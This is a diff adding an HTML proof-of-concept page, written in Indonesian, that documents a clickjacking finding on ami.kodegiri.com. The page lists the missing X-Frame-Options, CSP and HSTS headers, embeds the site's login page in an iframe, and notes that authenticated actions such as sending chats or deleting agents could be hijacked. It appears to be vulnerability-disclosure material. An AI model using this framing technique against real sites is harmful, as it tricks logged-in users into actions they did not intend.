@@ -1,0 +1,15 @@
+<!doctype html><html><head><meta charset="utf-8"><title>Clickjacking PoC - AMI</title>
+<style>
+body{background:#111827;color:#e5e7eb;font-family:system-ui,sans-serif;margin:0;padding:24px}
+h1{color:#f87171;font-size:20px;margin:0 0 6px}
+.box{background:#1f2937;border:1px solid #374151;border-radius:10px;padding:12px 16px;margin:10px 0;font-family:Consolas,monospace;font-size:13px}
+.ok{color:#34d399} .bad{color:#fca5a5}
+iframe{width:1200px;height:760px;border:3px solid #ef4444;border-radius:8px;background:#fff;display:block;margin-top:10px}
+.note{color:#fbbf24;font-size:13px}
+</style></head><body>
+<h1>PoC #9 - Clickjacking pada ami.kodegiri.com (tanpa X-Frame-Options / CSP frame-ancestors)</h1>
+<div class="box bad">HTTP response ami.kodegiri.com/login: &nbsp;<b>X-Frame-Options: (tidak ada)</b> &nbsp;|&nbsp; <b>Content-Security-Policy: (tidak ada)</b> &nbsp;|&nbsp; HSTS: (tidak ada)</div>
+<div class="box ok">Di bawah ini halaman ami.kodegiri.com di-embed di dalam halaman penyerang dan BERHASIL dirender (framable).</div>
+<div class="note">Catatan: AMI menyimpan token di localStorage (bukan cookie), jadi untuk user yang sudah login, halaman dalam iframe tetap terautentikasi -> blind clickjacking pada aksi (kirim chat, buat/hapus agent, ubah knowledge base, dsb). Tidak ada XFO/CSP yang mencegahnya.</div>
+<iframe src="https://ami.kodegiri.com/login"></iframe>
+</body></html>
